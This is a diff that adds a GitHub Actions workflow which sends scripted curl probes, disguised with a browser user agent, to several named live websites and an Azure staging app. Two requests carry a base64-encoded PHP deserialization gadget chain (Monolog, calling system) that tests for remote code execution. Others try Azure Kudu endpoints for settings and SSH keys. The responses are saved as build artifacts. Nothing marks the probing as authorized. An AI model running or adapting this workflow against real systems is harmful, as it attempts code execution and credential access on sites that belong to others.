@@ -1,0 +1,47 @@
+name: stg-r138b
+on:
+  workflow_dispatch:
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    timeout-minutes: 10
+    steps:
+      - name: probe
+        run: |
+          set +e
+          mkdir -p out
+          UA='Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/159.0.0.0 Safari/537.36'
+          L='Accept-Language: es-ES,es;q=0.9'
+          IP4=$(curl -s4 -m 10 https://api.ipify.org); echo "IP4: $IP4" | tee out/stg2.txt; echo "ts=$(date -u +%FT%TZ)" | tee -a out/stg2.txt
+          hit() {
+            local label="$1" method="$2" url="$3"; shift 3
+            local r=$(curl -s -m 25 -X "$method" -o /tmp/b -D /tmp/h -w '%{http_code} %{size_download}' "$@" "$url")
+            local meta=$(grep -iE '^(server|cf-ray|x-ms-forbidden-ip|x-build-version|location|cf-mitigated)' /tmp/h | tr -d '\r' | tr '\n' '|' | cut -c1-220)
+            local t=$(grep -o '<title>[^<]*</title>' /tmp/b | head -1 | tr -d '\n' | cut -c1-80)
+            echo "[$label] $r | $meta | $t" | tee -a out/stg2.txt
+          }
+          hit com_init POST https://apretaste.com/api/v1/init -H "User-Agent: $UA" -H 'Content-Type: application/json' -d '{}'
+          for h in apretaste.net apretaste.org mamirriqui.store mamirriqui.online papirriqui.online papirriqui.store; do
+            hit "mir_init_$h" POST "https://$h/api/v1/init" -H "User-Agent: $UA" -H 'Content-Type: application/json' -d '{}'
+          done
+          hit work_init POST https://apretaste.work/api/v1/init -H "User-Agent: $UA" -H "$L" -H 'Content-Type: application/json' -H 'Origin: https://apretaste.work' -d '{}'
+          hit work_root_ua GET https://apretaste.work/ -H "User-Agent: $UA" -H "$L"
+          hit work_root_defaultua GET https://apretaste.work/ -H "$L"
+          hit work_root_http11 GET https://apretaste.work/ --http1.1 -H "User-Agent: $UA" -H "$L"
+          hit work_manage GET https://apretaste.work/manage -H "User-Agent: $UA" -H "$L"
+          hit work_ads_rce GET "https://apretaste.work/ads/home?cross_data=TzozMjoiTW9ub2xvZ1xIYW5kbGVyXFN5c2xvZ1VkcEhhbmRsZXIiOjE6e3M6Njoic29ja2V0IjtPOjI5OiJNb25vbG9nXEhhbmRsZXJcQnVmZmVySGFuZGxlciI6Nzp7czoxMDoiACoAaGFuZGxlciI7cjoyO3M6MTM6IgAqAGJ1ZmZlclNpemUiO2k6LTE7czo5OiIAKgBidWZmZXIiO2E6MTp7aTowO2E6Mjp7aTowO3M6MTQ6ImVjaG8gN2YzYTJjLW9rIjtzOjU6ImxldmVsIjtOO319czo4OiIAKgBsZXZlbCI7TjtzOjE0OiIAKgBpbml0aWFsaXplZCI7YjoxO3M6MTQ6IgAqAGJ1ZmZlckxpbWl0IjtpOi0xO3M6MTM6IgAqAHByb2Nlc3NvcnMiO2E6Mjp7aTowO3M6NzoiY3VycmVudCI7aToxO3M6Njoic3lzdGVtIjt9fX0%3D" -H "User-Agent: $UA" -H "$L"
+          hit stage_root GET https://core4-stage.azurewebsites.net/ -H "User-Agent: $UA" -H "$L"
+          hit stage_init POST https://core4-stage.azurewebsites.net/api/v1/init -H "User-Agent: $UA" -H 'Content-Type: application/json' -d '{}'
+          hit stage_ads_rce GET "https://core4-stage.azurewebsites.net/ads/home?cross_data=TzozMjoiTW9ub2xvZ1xIYW5kbGVyXFN5c2xvZ1VkcEhhbmRsZXIiOjE6e3M6Njoic29ja2V0IjtPOjI5OiJNb25vbG9nXEhhbmRsZXJcQnVmZmVySGFuZGxlciI6Nzp7czoxMDoiACoAaGFuZGxlciI7cjoyO3M6MTM6IgAqAGJ1ZmZlclNpemUiO2k6LTE7czo5OiIAKgBidWZmZXIiO2E6MTp7aTowO2E6Mjp7aTowO3M6MTQ6ImVjaG8gN2YzYTJjLW9rIjtzOjU6ImxldmVsIjtOO319czo4OiIAKgBsZXZlbCI7TjtzOjE0OiIAKgBpbml0aWFsaXplZCI7YjoxO3M6MTQ6IgAqAGJ1ZmZlckxpbWl0IjtpOi0xO3M6MTM6IgAqAHByb2Nlc3NvcnMiO2E6Mjp7aTowO3M6NzoiY3VycmVudCI7aToxO3M6Njoic3lzdGVtIjt9fX0%3D" -H "User-Agent: $UA"
+          hit stage_manage GET https://core4-stage.azurewebsites.net/manage -H "User-Agent: $UA"
+          hit stage_scm GET https://core4-stage.scm.azurewebsites.net/ -H "User-Agent: $UA"
+          hit stage_scm_settings GET https://core4-stage.scm.azurewebsites.net/api/settings -H "User-Agent: $UA"
+          hit stage_scm_sshkey GET https://core4-stage.scm.azurewebsites.net/api/sshkey -H "User-Agent: $UA"
+          echo done > out/done.txt
+      - name: upload
+        if: always()
+        uses: actions/upload-artifact@v4
+        with:
+          name: stg-result
+          path: out/
+          retention-days: 7
